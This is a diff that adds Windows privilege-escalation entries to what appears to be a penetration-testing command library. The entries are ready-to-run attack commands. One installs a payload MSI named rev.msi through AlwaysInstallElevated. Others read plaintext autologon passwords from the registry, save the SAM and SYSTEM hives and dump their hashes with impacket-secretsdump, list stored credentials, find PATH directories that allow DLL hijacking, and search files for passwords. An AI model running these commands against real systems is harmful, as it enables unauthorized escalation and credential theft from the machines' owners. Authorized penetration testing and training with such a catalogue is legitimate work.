@@ -108,3 +108,81 @@
   when: target.os == windows
   command: runas /savecred /user:{{user}} "{{cmd}}"
   source: OffSec Pen-200/17. Windows Privilege Escalation.md
+
+- id: win-always-install-elevated
+  category: privesc-windows
+  title: AlwaysInstallElevated
+  description: When both installer policy keys are set, any MSI runs as SYSTEM.
+  roles: [target]
+  inputs: { msi: "C:\\Temp\\rev.msi" }
+  run_on: target
+  when: target.os == windows
+  steps:
+    - on: target
+      label: Confirm both keys are 1
+      cmd: reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated & reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+    - on: target
+      label: Install the payload MSI
+      cmd: msiexec /quiet /qn /i {{msi}}
+  source: reg, msiexec
+
+- id: win-autologon-creds
+  category: privesc-windows
+  title: Autologon credentials
+  description: Read plaintext autologon credentials left in the Winlogon registry key.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+  source: reg
+
+- id: win-sebackup-sam
+  category: privesc-windows
+  title: SeBackupPrivilege dump SAM
+  description: With backup rights, copy the SAM and SYSTEM hives and extract hashes offline.
+  roles: [target, attacker]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  steps:
+    - on: target
+      label: Save the hives
+      cmd: reg save HKLM\SAM C:\Temp\SAM & reg save HKLM\SYSTEM C:\Temp\SYSTEM
+    - on: attacker
+      label: Extract hashes offline
+      cmd: impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+  source: reg, impacket
+
+- id: win-cmdkey-list
+  category: privesc-windows
+  title: List stored credentials
+  description: Find saved credentials that may let you run commands as another user.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: cmdkey /list
+  source: cmdkey
+
+- id: win-dll-hijack-dirs
+  category: privesc-windows
+  title: Writable PATH for DLL hijack
+  description: Scan PATH directories for ones the user can write, a candidate for DLL hijacking.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: $env:Path -split ';' | ForEach-Object { if (Test-Path $_) { icacls $_ } }
+  source: icacls
+
+- id: win-cred-hunt-files
+  category: privesc-windows
+  title: Hunt credentials in files
+  description: Search common config and text files for passwords left on disk.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == windows
+  command: findstr /si password *.txt *.ini *.config *.xml
+  source: findstr
